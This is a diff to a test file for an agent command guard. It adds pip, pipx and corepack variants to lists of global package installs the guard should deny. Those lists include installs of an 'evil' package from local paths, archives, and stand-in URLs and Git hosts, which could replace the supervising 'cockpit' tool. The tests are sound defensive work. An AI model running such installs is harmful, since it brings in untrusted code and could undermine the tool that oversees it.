@@ -4711,7 +4711,7 @@ describe('guard rule overrides', () => {
         // A global install of a registry package is a write outside the roots, which a person may allow; a tool's own
         // configuration, and any package that may be the cockpit's under an agent's hand, stay the guard's.
         for (const command of ['npm i -g left-pad', 'cd web && npm install --global @s/left-pad@1.2.3 other@latest', 'uv tool install ruff@0.9.1', 'pipx install ruff==0.9.1',
-            'pip install --user requests']) {
+            'pip install --user requests', 'python3 -m pip install --user requests', 'corepack npm i -g left-pad']) {
             expect(judge(command, policy()), command).toMatchObject({ decision: 'deny', rule: 'outside-write', reason: expect.stringContaining('Install into the project') })
             expect(judge(command, ruled({ 'outside-write': 'allow' })), command).toMatchObject({ decision: 'defer', rule: 'outside-reach' })
         }
@@ -4720,6 +4720,8 @@ describe('guard rule overrides', () => {
             // The package at a path, archive, URL or Git source, or behind an alias or link, may call itself the cockpit.
             'npm i -g ./evil', 'cd evil && npm link', 'npm link ./evil', 'npm i -g evil.tgz', 'npm i -g left-pad@1.0-a.tgz', 'npm i -g left-pad ./evil', 'npm i -g', 'npm i -g file:evil', 'npm i -g o/evil',
             'npm i -g https://example.test/evil.tgz', 'npm i -g git+https://example.test/evil.git', 'npm i -g left-pad@npm:evil', 'npm i -g @b00dea/cockpit@1.0.0', 'npm i -g=true ./evil', 'npm i --global=true ./evil',
+            'python3 -m pip install --user ./evil', 'python3 -Im pip install --user ./evil', 'python3.12 -W ignore -mpip install --user ./evil', 'python3 -m pipx install ./evil',
+            'corepack npm i -g ./evil', 'corepack npm@11 i -g ./evil',
             'npm i --location global ./evil', 'npm i -gf left-pad', 'uv tool install ./evil', 'uv tool install --from ./evil left-pad', 'pipx install evil.whl', 'pip install --user ./evil', 'pip install --user -r evil.txt',
             // These read the registry or source from a file in the working directory, or take a Git source by name.
             'pnpm add -g left-pad', 'yarn global add left-pad', 'bun add -g left-pad', 'cargo install ripgrep', 'go install example.test/x@latest', 'gh extension install o/r',
